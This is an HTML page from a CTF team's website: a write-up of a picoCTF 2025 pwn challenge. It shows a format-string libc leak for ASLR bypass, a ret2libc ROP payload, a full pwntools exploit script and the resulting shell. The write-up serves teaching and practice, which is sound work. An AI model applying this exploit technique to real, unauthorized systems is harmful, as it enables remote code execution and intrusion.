@@ -1,0 +1,219 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>ret2libc with ASLR bypass — TGM-CTF</title>
+  <link rel="stylesheet" href="../css/style.css" />
+</head>
+<body>
+
+<!-- NAV -->
+<nav class="nav">
+  <a href="../index.html" class="nav-brand">
+    <span class="bracket">[</span>TGM<span class="accent">-CTF</span><span class="bracket">]</span>
+  </a>
+  <ul class="nav-links">
+    <li><a href="../index.html#about">About</a></li>
+    <li><a href="../index.html#achievements">Achievements</a></li>
+    <li><a href="../index.html#team">Team</a></li>
+    <li><a href="index.html" class="active">Writeups</a></li>
+    <li><a href="../index.html#contact">Contact</a></li>
+  </ul>
+  <button class="nav-toggle" aria-label="Toggle menu">&#9776;</button>
+</nav>
+
+<!-- PAGE HEADER -->
+<header class="page-header">
+  <div class="scanlines"></div>
+  <div class="container">
+    <div class="breadcrumb">
+      <a href="../index.html">Home</a>
+      <span class="breadcrumb-sep">/</span>
+      <a href="index.html">Writeups</a>
+      <span class="breadcrumb-sep">/</span>
+      <span>ret2libc with ASLR bypass</span>
+    </div>
+    <h1 class="page-title">ret2libc with ASLR bypass</h1>
+    <div class="writeup-info-bar">
+      <span class="writeup-cat cat-pwn">PWN</span>
+      <span class="writeup-info-item"><span class="label">CTF:</span> picoCTF 2025</span>
+      <span class="writeup-info-item"><span class="label">Points:</span> 500</span>
+      <span class="writeup-info-item"><span class="label">Author:</span> 0xTigger</span>
+      <span class="writeup-info-item"><span class="label">Date:</span> March 2025</span>
+    </div>
+  </div>
+</header>
+
+<!-- CONTENT -->
+<div class="container">
+  <div class="writeup-layout">
+
+    <!-- Article -->
+    <article class="writeup-article">
+
+      <h2 id="overview">Overview</h2>
+      <p>
+        This challenge gives us a 64-bit ELF binary with stack canaries disabled, NX enabled,
+        and ASLR active. The binary has a classic stack buffer overflow but we can't simply jump
+        to shellcode because the stack is non-executable. Instead, we need to leak a libc address
+        via a format string vulnerability, calculate libc base, and then do a ret2libc to call
+        <code>system("/bin/sh")</code>.
+      </p>
+
+      <h2 id="recon">Reconnaissance</h2>
+      <h3 id="checksec">Binary protections</h3>
+      <p>First, let's check what protections are enabled:</p>
+      <pre><code>$ checksec --file=vuln
+    Arch:     amd64-64-little
+    RELRO:    Partial RELRO
+    Stack:    No canary found
+    NX:       NX enabled
+    PIE:      No PIE (0x400000)</code></pre>
+      <p>
+        No stack canary, no PIE — that's good. NX means no shellcode, but without PIE the binary
+        is loaded at a fixed address, so we can use ROP gadgets from the binary itself to leak libc.
+      </p>
+
+      <h3 id="vuln">Finding the vulnerability</h3>
+      <p>Opening in Ghidra we find two interesting functions:</p>
+      <pre><code><span class="fn">leak</span>() {
+  <span class="kw">char</span> buf[<span class="num">64</span>];
+  printf(<span class="str">"Enter format: "</span>);
+  fgets(buf, <span class="num">64</span>, stdin);
+  printf(buf);           <span class="c">// &lt;-- format string vulnerability</span>
+}
+
+<span class="fn">overflow</span>() {
+  <span class="kw">char</span> buf[<span class="num">64</span>];
+  printf(<span class="str">"Enter input: "</span>);
+  gets(buf);             <span class="c">// &lt;-- stack overflow</span>
+}</code></pre>
+      <p>
+        The <code>leak()</code> function passes our input directly to <code>printf()</code> —
+        a classic format string bug. We can use <code>%p</code> specifiers to read stack values,
+        which will include a libc return address. Then <code>overflow()</code> gives us arbitrary
+        control of the return address.
+      </p>
+
+      <h2 id="exploit">Exploitation</h2>
+      <h3 id="leak-addr">Step 1 — Leak a libc address</h3>
+      <p>
+        Using <code>%p.%p.%p...</code> we enumerate the stack and look for a value that looks
+        like a libc address (starts with <code>0x7f</code>). After some testing, position 9
+        contains <code>__libc_start_main+128</code>:
+      </p>
+      <pre><code>$ python3 -c "print('%9\$p')" | ./vuln
+0x7f8a3c429d90</code></pre>
+      <p>We can subtract the known offset to get libc base:</p>
+      <pre><code><span class="c"># In pwntools</span>
+leaked = <span class="num">0x7f8a3c429d90</span>
+libc_base = leaked - libc.symbols[<span class="str">'__libc_start_main'</span>] - <span class="num">128</span>
+log.success(<span class="str">f"libc base: {hex(libc_base)}"</span>)</code></pre>
+
+      <h3 id="rop-chain">Step 2 — Build the ROP chain</h3>
+      <p>
+        With libc base known, we compute the address of <code>system()</code>, <code>/bin/sh</code>,
+        and find a <code>pop rdi; ret</code> gadget to set up the argument:
+      </p>
+      <pre><code>system_addr  = libc_base + libc.symbols[<span class="str">'system'</span>]
+binsh_addr   = libc_base + next(libc.search(<span class="str">b'/bin/sh'</span>))
+pop_rdi      = libc_base + next(libc.search(asm(<span class="str">'pop rdi; ret'</span>)))
+ret_gadget   = libc_base + next(libc.search(asm(<span class="str">'ret'</span>)))  <span class="c"># stack alignment</span>
+
+payload  = b<span class="str">'A'</span> * <span class="num">72</span>           <span class="c"># fill buffer + saved rbp</span>
+payload += p64(pop_rdi)
+payload += p64(binsh_addr)
+payload += p64(ret_gadget)     <span class="c"># align stack to 16 bytes for system()</span>
+payload += p64(system_addr)</code></pre>
+
+      <h3 id="full-exploit">Full exploit script</h3>
+      <pre><code><span class="kw">from</span> pwn <span class="kw">import</span> *
+
+elf  = ELF(<span class="str">'./vuln'</span>)
+libc = ELF(<span class="str">'./libc.so.6'</span>)
+p    = remote(<span class="str">'challenge.picoctf.org'</span>, <span class="num">12345</span>)
+
+<span class="c"># Stage 1: leak libc address</span>
+p.sendlineafter(<span class="str">b'format: '</span>, <span class="str">b'%9$p'</span>)
+leak     = int(p.recvline().strip(), <span class="num">16</span>)
+libc_base= leak - libc.symbols[<span class="str">'__libc_start_main'</span>] - <span class="num">128</span>
+log.success(<span class="str">f"libc @ {hex(libc_base)}"</span>)
+
+<span class="c"># Stage 2: ret2libc</span>
+system_addr = libc_base + libc.symbols[<span class="str">'system'</span>]
+binsh_addr  = libc_base + next(libc.search(<span class="str">b'/bin/sh'</span>))
+pop_rdi     = libc_base + next(libc.search(asm(<span class="str">'pop rdi; ret'</span>, arch=<span class="str">'amd64'</span>)))
+ret_gadget  = libc_base + next(libc.search(asm(<span class="str">'ret'</span>,         arch=<span class="str">'amd64'</span>)))
+
+payload  = b<span class="str">'A'</span> * <span class="num">72</span>
+payload += p64(pop_rdi)
+payload += p64(binsh_addr)
+payload += p64(ret_gadget)
+payload += p64(system_addr)
+
+p.sendlineafter(<span class="str">b'input: '</span>, payload)
+p.interactive()</code></pre>
+
+      <h2 id="result">Result</h2>
+      <pre><code>$ python3 exploit.py
+[*] Switching to interactive mode
+$ id
+uid=1000(ctf) gid=1000(ctf) groups=1000(ctf)
+$ cat flag.txt</code></pre>
+
+      <div class="flag-box">
+        <span class="flag-label">FLAG</span>
+        <span class="flag-value">picoCTF{r3t2l1bc_4sl r_byp4ss_d0ne_3c7a82f1}</span>
+      </div>
+
+      <!-- Prev / Next navigation -->
+      <nav class="writeup-nav" aria-label="Writeup navigation">
+        <a href="index.html" class="btn btn-ghost">&larr; All Writeups</a>
+      </nav>
+
+    </article>
+
+    <!-- Sidebar -->
+    <aside class="writeup-sidebar">
+      <div class="toc">
+        <div class="toc-title">// Contents</div>
+        <ol id="toc-list"></ol>
+      </div>
+      <div class="challenge-card">
+        <div class="challenge-card-title">// Challenge</div>
+        <div class="challenge-stat">
+          <span class="key">CTF</span>
+          <span class="val">picoCTF 2025</span>
+        </div>
+        <div class="challenge-stat">
+          <span class="key">Category</span>
+          <span class="val">PWN</span>
+        </div>
+        <div class="challenge-stat">
+          <span class="key">Points</span>
+          <span class="val">500</span>
+        </div>
+        <div class="challenge-stat">
+          <span class="key">Difficulty</span>
+          <span class="val">Medium</span>
+        </div>
+        <div class="challenge-stat">
+          <span class="key">Author</span>
+          <span class="val">0xTigger</span>
+        </div>
+      </div>
+    </aside>
+
+  </div>
+</div>
+
+<!-- FOOTER -->
+<footer class="footer">
+  <p><span class="bracket">[</span>TGM<span class="accent">-CTF</span><span class="bracket">]</span> &mdash; <span class="accent">root@tgm-ctf:~#</span> _</p>
+  <p class="footer-sub">Breaking things since day one.</p>
+</footer>
+
+<script src="../js/main.js"></script>
+</body>
+</html>
